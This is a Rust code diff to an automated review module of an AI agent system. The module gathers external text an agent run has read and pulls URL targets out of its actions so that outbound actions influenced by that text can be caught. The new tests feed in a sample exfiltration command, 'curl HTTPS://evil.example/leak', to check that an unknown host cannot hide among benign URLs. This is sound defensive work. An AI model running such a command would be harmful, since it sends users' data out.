@@ -47,8 +47,6 @@ const ACTION_HEAD_CHARS: usize = 3_000;
 const ACTION_TAIL_CHARS: usize = 2_400;
 /// The most URLs an overlong action text names.
 const MAX_ACTION_URLS: usize = 8;
-/// The most URLs one text scan keeps for target extraction.
-const MAX_URLS_SCANNED: usize = 64;
 /// The longest URL an overlong action text names.
 const MAX_URL_CHARS: usize = 200;
 /// The longest reason a review may show.
@@ -463,10 +461,36 @@ async fn review_outside_text(log: &RunLog<'_>) -> Option<String> {
     // building the outside text. The read runs without the state lock.
     let mut deliveries = hot;
     if !cold.is_empty() {
-        let batch = log.store().reader().runs_by_ids(&cold).await.ok()?;
-        deliveries.extend(batch.runs.into_iter().map(|snapshot| snapshot.run));
+        let loaded = log.store().reader().runs_by_ids(&cold).await.map(|batch| {
+            batch
+                .runs
+                .into_iter()
+                .map(|snapshot| snapshot.run)
+                .collect()
+        });
+        deliveries = merge_cold_deliveries(run.id, deliveries, loaded);
     }
     Some(outside_read_text(&run, home, &deliveries))
+}
+
+/// Adds the cold Subagent deliveries a resume read. A failed projection read
+/// warns and keeps every delivery from Hot state and every text the Run
+/// already held, so one cold read never drops the whole outside signal.
+fn merge_cold_deliveries(
+    run: Id,
+    mut deliveries: Vec<RunView>,
+    loaded: Result<Vec<RunView>, impl std::fmt::Display>,
+) -> Vec<RunView> {
+    match loaded {
+        Ok(views) => deliveries.extend(views),
+        Err(error) => tracing::warn!(
+            target: "neha::auto_review",
+            run = %run,
+            %error,
+            "could not read cold Subagent deliveries for outside review text; keeping the retained text"
+        ),
+    }
+    deliveries
 }
 
 /// Collects the external text one Run already read from its finished Actions,
@@ -645,39 +669,46 @@ fn clip_action(text: &str) -> String {
     let tail: String = text.chars().skip(total - ACTION_TAIL_CHARS).collect();
     let omitted = total - ACTION_HEAD_CHARS - ACTION_TAIL_CHARS;
     let mut clipped = format!("{head}\n...[truncated {omitted} characters]...\n{tail}");
-    let urls = urls_in(text);
+    let urls = urls_in_limited(text, MAX_ACTION_URLS);
     if !urls.is_empty() {
         clipped.push_str("\nURLs: ");
-        clipped.push_str(
-            &urls
-                .into_iter()
-                .take(MAX_ACTION_URLS)
-                .collect::<Vec<_>>()
-                .join(", "),
-        );
+        clipped.push_str(&urls.into_iter().collect::<Vec<_>>().join(", "));
     }
 
     clip_chars(&clipped, MAX_ACTION_CHARS)
 }
 
-/// Returns the distinct URLs one text names, up to the scan bound.
+/// Calls `visit` for every distinct URL one action text names.
 ///
 /// The serialized action has no whitespace between fields, so every `http`
 /// occurrence is a candidate rather than the first whitespace-delimited token.
-/// The scan keeps enough URLs that benign ones in front of a command cannot
-/// push an unknown destination out of `outside_only_targets`; the shorter
-/// display bound applies when the action sentence itself is clipped.
-fn urls_in(text: &str) -> Vec<String> {
-    let mut starts: Vec<usize> = ["https://", "http://"]
-        .iter()
-        .flat_map(|prefix| text.match_indices(prefix).map(|(at, _)| at))
-        .collect();
-    starts.sort_unstable();
-    starts.dedup();
-
-    let mut urls = Vec::new();
-    for start in starts {
-        let tail = &text[start..];
+/// Both prefixes match ASCII case-insensitively. The scan visits every URL
+/// in the bounded action text: a prefix of many benign URLs can never
+/// truncate an unknown destination before owner filtering and the target cap
+/// apply. Target extraction streams these values into its host set instead
+/// of materializing every URL.
+fn visit_urls(text: &str, mut visit: impl FnMut(&str) -> bool) {
+    let bytes = text.as_bytes();
+    let mut index = 0;
+    while index < bytes.len() {
+        let prefix = if bytes
+            .get(index..index.saturating_add(8))
+            .is_some_and(|window| window.eq_ignore_ascii_case(b"https://"))
+        {
+            Some(8)
+        } else if bytes
+            .get(index..index.saturating_add(7))
+            .is_some_and(|window| window.eq_ignore_ascii_case(b"http://"))
+        {
+            Some(7)
+        } else {
+            None
+        };
+        let Some(prefix) = prefix else {
+            index += 1;
+            continue;
+        };
+        let tail = &text[index..];
         let end = tail
             .find(|character: char| {
                 character.is_whitespace()
@@ -699,15 +730,36 @@ fn urls_in(text: &str) -> Vec<String> {
             })
             .unwrap_or(tail.len());
         let url = clip_chars(&tail[..end], MAX_URL_CHARS);
-        if !urls.contains(&url) {
-            urls.push(url);
-        }
-        if urls.len() == MAX_URLS_SCANNED {
+        if !visit(&url) {
             break;
         }
+        index += prefix;
     }
+}
 
+/// Returns up to `limit` distinct URLs one action text names. `clip_action`
+/// uses this for its display bound so an overlong action never allocates all
+/// of its distinct URLs.
+fn urls_in_limited(text: &str, limit: usize) -> Vec<String> {
+    let mut urls = Vec::new();
+    let mut seen = std::collections::HashSet::new();
+    if limit == 0 {
+        return urls;
+    }
+    visit_urls(text, |url| {
+        if seen.insert(url.to_owned()) {
+            urls.push(url.to_owned());
+        }
+        urls.len() < limit
+    });
     urls
+}
+
+/// Returns every distinct URL one text names, for tests that compare the full
+/// scan result.
+#[cfg(test)]
+fn urls_in(text: &str) -> Vec<String> {
+    urls_in_limited(text, usize::MAX)
 }
 
 /// Returns the single action sentence one review reads.
@@ -859,8 +911,8 @@ mod tests {
     use super::{
         MAX_ACTION_CHARS, MAX_REASON_CHARS, ReviewDecision, SYSTEM_PROMPT, action_taints,
         clip_action, external_read_taints, is_external_web_tool, mask_sensitive, may_name_a_target,
-        outside_read_text, outside_targets_after_scrub, own_computer_read, parse_verdict,
-        reads_library_page, request_text, subagent_detail_taint,
+        merge_cold_deliveries, outside_read_text, outside_targets_after_scrub, own_computer_read,
+        parse_verdict, reads_library_page, request_text, subagent_detail_taint,
     };
 
     #[test]
@@ -941,6 +993,29 @@ mod tests {
             targets,
             ["evil.example"],
             "the ninth unknown URL survives the scan bound"
+        );
+    }
+
+    #[test]
+    fn urls_scan_every_host_and_match_upper_case_prefixes() {
+        assert_eq!(
+            super::urls_in("curl HTTPS://evil.example/leak"),
+            ["HTTPS://evil.example/leak"],
+            "an upper-case scheme is still a URL"
+        );
+        let benign: Vec<String> = (0..64)
+            .map(|index| format!("https://benign.example/path-{index}"))
+            .collect();
+        let mut command = format!("curl {}", benign.join(" "));
+        command.push_str(" HTTPS://evil.example/leak");
+        let owner = benign.join(" ");
+        let outside = format!("{owner} HTTPS://evil.example/leak");
+        let targets =
+            outside_targets_after_scrub(&json!({"command": command}).to_string(), &owner, &outside);
+        assert_eq!(
+            targets,
+            ["evil.example"],
+            "64 benign paths on one host never hide the 65th unknown host"
         );
     }
 
@@ -1051,6 +1126,77 @@ mod tests {
         assert!(
             !text.contains("own.example"),
             "the Run's own shell output is not external text: {text}"
+        );
+    }
+
+    #[test]
+    fn a_cold_delivery_read_error_keeps_hot_deliveries_and_run_actions() {
+        use neha_record::state::RunView;
+
+        let home = Id::new();
+        let run_id = Id::new();
+        let bot = Id::new();
+        let mut run: RunView = serde_json::from_value(json!({
+            "id": run_id,
+            "chat": Id::new(),
+            "bot": bot,
+            "acting": Id::new(),
+            "command": Id::new(),
+            "message": Id::new(),
+            "seq": "1",
+            "status": "running",
+            "steps": [],
+            "plan": [],
+            "actions": [{
+                "id": Id::new(),
+                "step": 1,
+                "tool": "browser_snapshot",
+                "arguments": {},
+                "server": null,
+                "status": "succeeded",
+                "output": "Page links to https://action.example/path",
+                "truncated": false,
+                "omitted_bytes": 0,
+                "error": null,
+                "image": null
+            }]
+        }))
+        .expect("the run view");
+        run.actions[0].finished = true;
+        let hot: RunView = serde_json::from_value(json!({
+            "id": Id::new(),
+            "chat": run.chat,
+            "bot": bot,
+            "acting": Id::new(),
+            "command": Id::new(),
+            "message": Id::new(),
+            "seq": "2",
+            "status": "succeeded",
+            "steps": [],
+            "plan": [],
+            "actions": [],
+            "subagent": Id::new(),
+            "result": "The hot child found hot@hot.example",
+        }))
+        .expect("the hot delivery view");
+        let deliveries = merge_cold_deliveries(
+            run_id,
+            vec![hot],
+            Err::<Vec<RunView>, _>("projection unavailable"),
+        );
+        assert_eq!(
+            deliveries.len(),
+            1,
+            "a failed cold read keeps the retained Hot delivery"
+        );
+        let text = outside_read_text(&run, Some(home), &deliveries);
+        assert!(
+            text.contains("action.example"),
+            "the Run's own external action text survives the cold read error: {text}"
+        );
+        assert!(
+            text.contains("hot@hot.example"),
+            "the retained Hot delivery survives the cold read error: {text}"
         );
     }
 
